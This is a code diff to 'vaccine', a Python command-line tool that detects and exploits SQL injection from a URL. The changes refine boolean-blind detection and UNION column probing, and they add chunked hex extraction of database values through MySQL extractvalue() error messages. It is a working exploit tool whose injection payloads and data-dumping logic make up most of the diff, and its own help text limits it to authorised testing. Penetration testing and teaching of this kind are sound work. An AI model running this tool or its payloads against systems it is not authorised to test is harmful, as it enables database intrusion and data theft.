@@ -39,6 +39,8 @@ TIME_THRESHOLD = 4.0          # a response slower than this confirms it
 MARK = "qZx"                  # unlikely tag used to find reflected columns
 DELIM = "VxV"                # sentinel wrapped around extracted values
 MAX_COLUMNS = 15             # how far UNION/ORDER BY column probing goes
+ERROR_CHUNK = 24             # hex digits read per extractvalue error (see below)
+EXIT_FOUND, EXIT_ERROR, EXIT_NONE = 0, 1, 2
 
 # Verbose SQL error signatures -> engine. Enough to fingerprint from one error.
 ENGINE_ERRORS = [
@@ -213,11 +215,11 @@ class Finding:
     def __init__(self, param):
         self.param = param
         self.context = None          # "numeric" or "string"
-        self.techniques = []         # [(technique, payload)]
+        self.techniques = []         # [(technique, payload, detail)]
         self.engine = None
 
-    def add(self, technique, payload):
-        self.techniques.append((technique, payload))
+    def add(self, technique, payload, detail=None):
+        self.techniques.append((technique, payload, detail))
 
     @property
     def vulnerable(self):
@@ -281,7 +283,16 @@ class Scanner:
         """A true and a false condition must give two different pages, neither a
         DB error, with one of them matching the original page. This catches both
         a value whose original page is 'content' (AND) and one whose original
-        page is 'empty' (OR), so it works for a product listing and a login."""
+        page is 'empty' (OR), so it works for a product listing and a login.
+
+        "Different" is not a similarity threshold: on a login, "Logged in as
+        admin" vs "Invalid credentials" is a few words in a big page (97 %
+        similar), so any threshold loose enough to tolerate noise misses it.
+        Instead the two normalised pages must not be equal (normalize() masks
+        digits, so the 1=1 / 1=2 of a reflected payload does not count), and
+        the pair is sent a second time and must give the same two pages again:
+        a page that changes on its own (tokens, ads) is not a true/false
+        signal, so it cannot become a false positive."""
         base = normalize(self.get_baseline().body)
         for context, t, f in [
             ("numeric", f"{value} AND 1=1-- -", f"{value} AND 1=2-- -"),
@@ -293,8 +304,13 @@ class Scanner:
             if self.match_engine(bt) or self.match_engine(bf):
                 continue
             rt, rf = normalize(bt), normalize(bf)
-            if similar(rt, rf) < 0.95 \
-                    and (similar(rt, base) > 0.95 or similar(rf, base) > 0.95):
+            if rt == rf:
+                continue
+            if not (similar(rt, base) > 0.95 or similar(rf, base) > 0.95):
+                continue
+            again_t = normalize(self.request(finding.param, t).body)
+            again_f = normalize(self.request(finding.param, f).body)
+            if again_t == rt and again_f == rf:
                 finding.context = finding.context or context
                 finding.add("boolean-based blind",
                             f"{finding.param}={t}")
@@ -327,13 +343,14 @@ class Scanner:
             count = self._order_by_count(finding, value, context)
             if not count:
                 continue
-            pos, engine = self._reflected_column(finding, value, context, count)
+            pos, engine, payload = self._reflected_column(finding, value,
+                                                          context, count)
             if pos is not None:
                 finding.context = finding.context or context
                 if engine:
                     finding.engine = finding.engine or engine
                 finding._union = (context, count, pos)
-                finding.add("UNION-based",
+                finding.add("UNION-based", f"{finding.param}={payload}",
                             f"{count} columns, reflected at position {pos + 1}")
                 return True
         return False
@@ -371,11 +388,11 @@ class Scanner:
         if engine:
             # The UNION did not run: the payload (markers included) only shows up
             # because the query broke and the error is echoed. Not a reflection.
-            return None, engine
+            return None, engine, payload
         for i, m in enumerate(markers):
             if m in resp.body:
-                return i, engine
-        return None, engine
+                return i, engine, payload
+        return None, engine, payload
 
     # -- extraction ---------------------------------------------------------
 
@@ -409,14 +426,29 @@ class Scanner:
         return self._between(resp.body)
 
     def _extract_error(self, finding, dialect, expr):
+        """MySQL extractvalue() puts its argument in the XPATH error message,
+        but only the first 32 characters, and the page may escape what it
+        shows (this target prints a newline as the two characters \\n). So
+        the value travels as HEX() - only 0-9A-F, nothing to escape - and is
+        read ERROR_CHUNK hex digits at a time with MID(); 0x7e (~) + the two
+        sentinels + 24 digits = 31 characters, under the limit. A chunk
+        shorter than ERROR_CHUNK is the last one."""
         value = dict(self.params)[finding.param]
-        inner = f"SELECT CONCAT({dialect.hexlit(DELIM)},({expr}),{dialect.hexlit(DELIM)})"
-        sql = f"AND extractvalue(1,concat(0x7e,({inner})))"
-        payload = self._wrap_injection(value, finding.context or "numeric", sql)
-        resp = self.request(finding.param, payload)
-        m = re.search(re.escape(DELIM) + r"(.*?)(" + re.escape(DELIM) + r"|')",
-                      resp.body, re.S)
-        return html.unescape(m.group(1)) if m else None
+        delim = dialect.hexlit(DELIM)
+        digits = ""
+        while True:
+            chunk = f"MID(HEX(({expr})),{len(digits) + 1},{ERROR_CHUNK})"
+            sql = (f"AND extractvalue(1,concat(0x7e,"
+                   f"(SELECT CONCAT({delim},{chunk},{delim}))))")
+            payload = self._wrap_injection(value, finding.context or "numeric", sql)
+            resp = self.request(finding.param, payload)
+            m = re.search(re.escape(DELIM) + r"([0-9A-F]*)" + re.escape(DELIM),
+                          resp.body)
+            if not m and not digits:  # no error at all: NULL, or no channel
+                return None
+            digits += m.group(1) if m else ""
+            if not m or len(m.group(1)) < ERROR_CHUNK:
+                return bytes.fromhex(digits).decode("utf-8", "replace")
 
     @staticmethod
     def _between(body):
@@ -462,8 +494,8 @@ def run(args):
             print("    not injectable")
             results.append(report(finding, None))
             continue
-        for tech, payload in finding.techniques:
-            print(f"    [+] {tech}: {payload}")
+        for tech, payload, detail in finding.techniques:
+            print(f"    [+] {tech}: {payload}" + (f"  ({detail})" if detail else ""))
         if finding.engine:
             print(f"    [+] engine: {finding.engine}")
         data = exploit(scanner, finding) if finding.engine else {}
@@ -473,7 +505,7 @@ def run(args):
     vulnerable = any(r["vulnerable"] for r in results)
     print(f"\n{'[!] VULNERABLE' if vulnerable else '[-] no injection found'}"
           f"  (results saved to {args.outfile})")
-    return 0 if vulnerable else 2
+    return EXIT_FOUND if vulnerable else EXIT_NONE
 
 
 def exploit(scanner, finding):
@@ -512,7 +544,8 @@ def report(finding, data):
         "vulnerable": finding.vulnerable,
         "engine": finding.engine,
         "context": finding.context,
-        "techniques": [{"type": t, "payload": p} for t, p in finding.techniques],
+        "techniques": [dict(type=t, payload=p, **({"detail": d} if d else {}))
+                       for t, p, d in finding.techniques],
         "data": data or {},
     }
 
@@ -560,8 +593,17 @@ def parse_pairs(text):
     return urllib.parse.parse_qsl(text, keep_blank_values=True)
 
 
+class Parser(argparse.ArgumentParser):
+    """argparse exits with 2 on a usage error, but 2 already means "no
+    injection found": usage errors exit with EXIT_ERROR (1) like the rest."""
+
+    def error(self, message):
+        self.print_usage(sys.stderr)
+        self.exit(EXIT_ERROR, f"{self.prog}: error: {message}\n")
+
+
 def parse_args(argv):
-    parser = argparse.ArgumentParser(
+    parser = Parser(
         prog="vaccine",
         description="Detect and exploit SQL injection from a URL. "
                     "Use only against targets you are authorised to test.")
@@ -590,7 +632,7 @@ def main():
         sys.exit(run(args))
     except VaccineError as e:
         print(f"vaccine: {e}", file=sys.stderr)
-        sys.exit(1)
+        sys.exit(EXIT_ERROR)
     except KeyboardInterrupt:
         sys.exit(130)
 
